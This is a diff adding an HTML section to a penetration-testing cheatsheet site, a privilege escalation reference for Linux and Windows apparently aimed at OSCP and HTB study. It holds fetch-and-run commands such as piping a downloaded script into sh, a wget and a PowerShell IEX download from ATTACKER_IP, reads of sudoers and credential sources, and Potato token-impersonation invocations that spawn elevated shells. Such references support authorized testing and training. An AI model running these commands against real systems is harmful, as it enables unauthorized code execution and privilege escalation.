@@ -1,0 +1,63 @@
+<section class="tool-section" id="privesc" data-category="Post-Exploitation">
+  <div class="section-header">
+    <div class="section-icon">⬆️</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Post-Exploitation</div>
+      <h1 class="section-title">Privilege Escalation Cheatsheet</h1>
+      <div class="section-desc">Quick reference for Linux and Windows privilege escalation vectors. Use linpeas/winpeas for automated enumeration, then investigate manually.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span><span class="badge badge-cpts">CPTS</span></div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Linux PrivEsc Vectors</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh" data-desc="Run linpeas for automated privesc enum">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Run LinPEAS</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+# Or transfer and run:
+wget http://ATTACKER_IP/linpeas.sh -O /tmp/lp.sh && bash /tmp/lp.sh 2>/dev/null | tee /tmp/lp.txt</div><div class="cmd-desc">LinPEAS finds 95%+ of Linux privesc paths. Red = critical, yellow = investigate. Focus on SUID, sudo rights, cron, writable paths, capabilities.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="sudo -l\ncat /etc/sudoers 2>/dev/null\nfind / -perm -u=s -type f 2>/dev/null\ngetcap -r / 2>/dev/null\ncat /etc/crontab; ls -la /etc/cron*" data-desc="Manual Linux PrivEsc checklist">
+        <div class="cmd-card-header"><span class="cmd-label">Manual PrivEsc Checklist</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'sudo -l\ncat /etc/sudoers 2>/dev/null\nfind / -perm -u=s -type f 2>/dev/null\ngetcap -r / 2>/dev/null\ncat /etc/crontab')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">sudo -l                           # Sudo rights
+find / -perm -u=s -type f 2>/dev/null  # SUID
+getcap -r / 2>/dev/null           # Capabilities
+cat /etc/crontab                  # Cron jobs
+cat /proc/1/cgroup                # Are we in Docker?
+env                               # Environment vars
+history                           # Command history</div><div class="cmd-desc">Manual checklist when automated tools aren't available. Memorize for OSCP. Each item is a potential privesc path.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Windows PrivEsc Vectors</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/winpeas.exe')" data-desc="Run WinPEAS">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Run WinPEAS</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# Transfer winpeas.exe and run:\n.\\winpeas.exe | Tee-Object -FilePath C:\\Temp\\winpeas.txt')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Transfer and run:
+.\winpeas.exe | Tee-Object -FilePath C:\Temp\winpeas.txt
+# Or bat version (less AV detection):
+.\winpeas.bat</div><div class="cmd-desc">WinPEAS checks: unquoted service paths, weak service permissions, AlwaysInstallElevated, stored credentials, autologon, DPAPI, and more.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="whoami /priv\nnet user %username%\nnet localgroup administrators\nwmic service get name,pathname,startname | findstr /i /v 'c:\\windows'" data-desc="Windows manual privesc checks">
+        <div class="cmd-card-header"><span class="cmd-label">Windows Manual Checks</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'whoami /priv\nnet user %username%\nnet localgroup administrators\nwmic service get name,pathname,startname | findstr /i /v \"c:\\\\windows\"')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">whoami /priv                    # Token privileges
+net user %username%            # User info
+net localgroup administrators  # Admin group
+systeminfo | findstr /i 'hotfix' # Patches
+wmic service get name,pathname,startname | findstr /i /v 'c:\windows'
+sc qc ServiceName              # Service config
+accesschk.exe -uwcqv "Users" * # Weak service perms</div><div class="cmd-desc">Key checks: SeImpersonatePrivilege (Potato attacks), SeDebugPrivilege, unquoted paths, weak service ACLs, AlwaysInstallElevated.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Token Impersonation (Potato Attacks)</div>
+    <div class="table-wrap">
+      <table class="ref-table">
+        <tr><th>Technique</th><th>Trigger Condition</th><th>Tool</th></tr>
+        <tr><td>PrintSpoofer</td><td>SeImpersonatePrivilege + Windows ≤ 2019</td><td>PrintSpoofer.exe -i -c cmd</td></tr>
+        <tr><td>GodPotato</td><td>SeImpersonatePrivilege</td><td>GodPotato.exe -cmd "cmd /c whoami"</td></tr>
+        <tr><td>JuicyPotato</td><td>SeImpersonatePrivilege (older OS)</td><td>JuicyPotato.exe -t * -p cmd.exe -l 9999</td></tr>
+        <tr><td>SweetPotato</td><td>SeImpersonatePrivilege, modern OS</td><td>SweetPotato.exe -e EfsRpc -p shell.exe</td></tr>
+      </table>
+    </div>
+  </div>
+</section>
